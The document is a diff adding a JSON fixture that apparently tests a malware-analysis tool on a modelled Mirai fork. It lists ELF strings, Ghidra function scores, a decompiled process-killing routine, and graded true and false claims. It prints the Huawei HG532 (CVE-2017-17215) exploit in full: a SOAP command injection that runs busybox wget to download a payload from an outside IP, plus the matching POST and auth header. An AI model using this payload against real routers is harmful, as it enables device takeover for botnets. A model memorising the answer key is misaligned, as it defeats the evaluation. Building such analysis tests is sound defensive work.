@@ -1,0 +1,165 @@
+{
+ "name": "Mirai fork with HG532 exploit and XOR tables (capture 010cfc29)",
+ "about": "Modelled on a real MIPS capture that scored 40 with no family. The ELF is rebuilt from its strings (header only, cannot run) and analysed again, so the XOR-decoded C2 name is citable.",
+ "elf_strings": [
+  "<s:Envelope xmlns:s=\"http://schemas.xmlsoap.org/soap/envelope/\"><NewStatusURL>$(/bin/busybox wget -g 198.51.100.40 -l /tmp/.oxy -r /x.mpsl)</NewStatusURL></s:Envelope>",
+  "POST /ctrlt/DeviceUpgrade_1 HTTP/1.1\r\nAuthorization: Digest username=\"dslf-config\", realm=\"HuaweiHomeGateway\", response=\"3612f843a42db38f48f59d2a3597e19c\", algorithm=\"MD5\"",
+  "&y{fj&",
+  "&lql",
+  "&dhyz",
+  "&y{fj&gl}&}jy",
+  "zpz|ymh}l{",
+  "B@EEH]]B",
+  "KFNFD@YZ",
+  "j;'lqhdyel'gl}",
+  "VSZ^Y",
+  "DREA^TR",
+  "SRQVB[C",
+  "GVDD@XES",
+  "DBGGXEC",
+  "T_VYPRZR"
+ ],
+ "elf_machine": 8,
+ "sample": {
+  "names": [
+   "MMaaRRiiOisecTanee.mpsl"
+  ],
+  "malwarebazaar": {
+   "status": "found",
+   "signature": "Mirai",
+   "tags": [
+    "Mirai"
+   ]
+  },
+  "yara": {
+   "matches": []
+  }
+ },
+ "ghidra": {
+  "functions": [
+   {
+    "name": "FUN_0040b3c0",
+    "address": "0040b3c0",
+    "size": 900,
+    "score": 16,
+    "why": [
+     "calls recv, send, fork, socket"
+    ]
+   },
+   {
+    "name": "FUN_0040c270",
+    "address": "0040c270",
+    "size": 300,
+    "score": 6,
+    "why": [
+     "calls kill, readlink"
+    ]
+   },
+   {
+    "name": "FUN_00417b40",
+    "address": "00417b40",
+    "size": 60,
+    "score": 2,
+    "why": [
+     "direct kernel calls: sendto"
+    ]
+   }
+  ],
+  "strings": [
+   {
+    "address": "0041a8ec",
+    "value": "<s:Envelope xmlns:s=\"http://schemas.xmlsoap.org/soap/envelope/\"><NewStatusURL>$(/bin/busybox wget -g 198.51.100.40 -l /tmp/.oxy -r /x.mpsl)</NewStatusURL></s:Envelope>",
+    "used_by": [
+     "FUN_0040b3c0"
+    ]
+   },
+   {
+    "address": "0041aadc",
+    "value": "POST /ctrlt/DeviceUpgrade_1 HTTP/1.1\r\nAuthorization: Digest username=\"dslf-config\", realm=\"HuaweiHomeGateway\", response=\"3612f843a42db38f48f59d2a3597e19c\", algorithm=\"MD5\"",
+    "used_by": [
+     "FUN_0040b3c0"
+    ]
+   }
+  ],
+  "decompiled": [
+   {
+    "name": "FUN_0040c270",
+    "address": "0040c270",
+    "c": "void FUN_0040c270(void) {\n  d = opendir(\"/proc/\");\n  while ((e = readdir(d))) { readlink(path,buf,0x40); if (match(buf)) kill(pid,9); }\n}"
+   }
+  ]
+ },
+ "claims": [
+  {
+   "truth": true,
+   "text": "It spreads by exploiting Huawei HG532 routers (CVE-2017-17215) through /ctrlt/DeviceUpgrade_1.",
+   "kind": "propagation",
+   "confidence": "confirmed",
+   "evidence": [
+    "0x0041aadc",
+    "0x0040b3c0"
+   ]
+  },
+  {
+   "truth": true,
+   "text": "Its C2 host c2.example.net is hidden in an XOR-encoded string table.",
+   "kind": "c2",
+   "confidence": "likely",
+   "evidence": [
+    "table:x09-7"
+   ],
+   "expect": "speculative",
+   "why_expect": "no connect code is cited, so C2 stays speculative; the host itself is found"
+  },
+  {
+   "truth": true,
+   "text": "It is a Mirai variant.",
+   "kind": "family",
+   "confidence": "confirmed",
+   "family": "Mirai",
+   "evidence": [
+    "malwarebazaar"
+   ],
+   "expect": "likely"
+  },
+  {
+   "truth": true,
+   "text": "It kills other processes it finds by reading /proc and calling kill.",
+   "kind": "competitor_killing",
+   "confidence": "likely",
+   "evidence": [
+    "0x0040c270"
+   ]
+  },
+  {
+   "truth": false,
+   "why": "the hex is an HTTP Digest MD5 response, not a wallet",
+   "text": "It mines cryptocurrency to Bitcoin wallet 3612f843a42db38f48f59d2a3597e19c.",
+   "kind": "capability",
+   "confidence": "likely",
+   "evidence": [
+    "0x0041aadc"
+   ]
+  },
+  {
+   "truth": false,
+   "why": "SOAP namespace, not a server",
+   "text": "It contacts its C2 at schemas.xmlsoap.org.",
+   "kind": "c2",
+   "confidence": "confirmed",
+   "evidence": [
+    "0x0041a8ec"
+   ]
+  },
+  {
+   "truth": false,
+   "why": "nothing writes a startup location",
+   "text": "It persists across reboots with a cron job.",
+   "kind": "persistence",
+   "confidence": "likely",
+   "evidence": [
+    "0x0040b3c0"
+   ]
+  }
+ ]
+}
